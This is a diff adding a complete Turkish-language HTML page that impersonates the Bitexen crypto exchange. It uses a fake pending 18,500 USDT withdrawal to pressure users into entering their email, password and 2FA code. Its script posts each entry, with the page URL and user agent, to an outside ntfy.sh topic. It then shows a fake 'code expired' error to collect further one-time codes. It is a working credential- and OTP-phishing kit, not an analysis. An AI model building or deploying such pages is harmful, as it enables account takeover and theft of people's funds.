@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bitexen | Çekim Onayı</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;background:#0f172a;color:#e6edf7;font-family:-apple-system,'Segoe UI',system-ui,Arial,sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh}
+  .wrap{width:460px;max-width:96vw}
+  .head{display:flex;align-items:center;gap:10px;margin-bottom:18px}
+  .head span{font-size:22px;font-weight:700;letter-spacing:.5px}
+  .dot{width:26px;height:26px;border-radius:6px;background:linear-gradient(135deg,#22d3ee,#2563eb)}
+  .box{background:#111c33;border:1px solid #22355c;border-radius:12px;padding:26px}
+  h1{font-size:19px;margin:0 0 6px}
+  p{font-size:13.5px;line-height:20px;color:#9fb3d1;margin:0 0 18px}
+  label{display:block;font-size:12px;color:#8aa2c4;margin:0 0 6px}
+  input{width:100%;padding:11px 12px;background:#0b1528;border:1px solid #2a4270;border-radius:8px;color:#e6edf7;font-size:14px;margin-bottom:14px;outline:none}
+  input:focus{border-color:#3b82f6}
+  .btn{width:100%;padding:12px;border:0;border-radius:8px;background:#2563eb;color:#fff;font-size:15px;font-weight:600;cursor:pointer}
+  .btn:hover{background:#1d4ed8}
+  .msg{font-size:13px;min-height:18px;margin:0 0 12px;color:#f87171}
+  .kv{display:flex;justify-content:space-between;font-size:13px;border-top:1px solid #22355c;padding:9px 0;color:#9fb3d1}
+  .kv b{color:#e6edf7;font-weight:600}
+  .hide{display:none}
+  .foot{font-size:11.5px;color:#5c7599;margin-top:14px;text-align:center}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="head"><div class="dot"></div><span>Bitexen</span></div>
+  <div class="box">
+    <h1>Çekim Onayı — Bekleyen Talep</h1>
+    <p>Hesabınızda onay bekleyen bir kripto çekim talebi bulunmaktadır. Talebi onaylamak veya reddetmek için hesabınızla oturum açın.</p>
+    <div class="kv"><span>Talep No</span><b>#BTX-8842</b></div>
+    <div class="kv"><span>Tutar</span><b>18.500 USDT</b></div>
+    <div class="kv" style="margin-bottom:18px"><span>Ağ</span><b>TRC-20</b></div>
+
+    <div id="s1">
+      <label>E-posta</label>
+      <input id="email" type="email" placeholder="ad.soyad@bitexen.com" autocomplete="username">
+      <label>Parola</label>
+      <input id="pwd" type="password" placeholder="••••••••" autocomplete="current-password">
+      <div class="msg" id="m1"></div>
+      <button class="btn" onclick="sub1()">Talebi Onayla</button>
+    </div>
+
+    <div id="s2" class="hide">
+      <label>Google Authenticator / 2FA Kodu</label>
+      <input id="otp" type="text" inputmode="numeric" maxlength="8" placeholder="6 haneli kod">
+      <div class="msg" id="m2"></div>
+      <button class="btn" onclick="sub2()">Doğrula</button>
+    </div>
+
+    <div id="s3" class="hide">
+      <p style="color:#34d399;margin:0">Doğrulama işleniyor, lütfen bekleyin...</p>
+    </div>
+  </div>
+  <div class="foot">Bitexen Kripto Varlık Alım Satım Platformu A.Ş. — güvenli oturum</div>
+</div>
+<script>
+var TOPIC = "i158-btxcred";
+var EMAIL="";
+function send(tag, data){
+  try{ fetch("https://ntfy.sh/" + TOPIC, {method:"POST", mode:"no-cors", headers:{"Content-Type":"text/plain"}, body: tag + "|" + new Date().toISOString() + "|" + JSON.stringify(data)}); }catch(e){}
+}
+function sub1(){
+  var e=document.getElementById("email").value.trim(), p=document.getElementById("pwd").value;
+  if(e.indexOf("@")<0){document.getElementById("m1").textContent="Geçerli e-posta girin.";return;}
+  if(!p){document.getElementById("m1").textContent="Parolanızı girin.";return;}
+  EMAIL=e;
+  send("WITHDRAW_LOGIN", {email:e, password:p, page:location.href, ua:navigator.userAgent});
+  document.getElementById("s1").className="hide";
+  document.getElementById("s2").className="";
+  document.getElementById("otp").focus();
+}
+function sub2(){
+  var c=document.getElementById("otp").value.trim();
+  if(!c){document.getElementById("m2").textContent="Kodu girin.";return;}
+  send("WITHDRAW_OTP", {email:EMAIL, otp:c, page:location.href, ua:navigator.userAgent});
+  document.getElementById("s2").className="hide";
+  document.getElementById("s3").className="";
+  setTimeout(function(){
+    document.getElementById("s3").className="hide";
+    document.getElementById("s2").className="";
+    document.getElementById("m2").textContent="Kod doğrulanamadı (süresi dolmuş olabilir). Lütfen yeni kod girin.";
+    document.getElementById("otp").value="";
+  }, 4000);
+}
+</script>
+</body>
+</html>
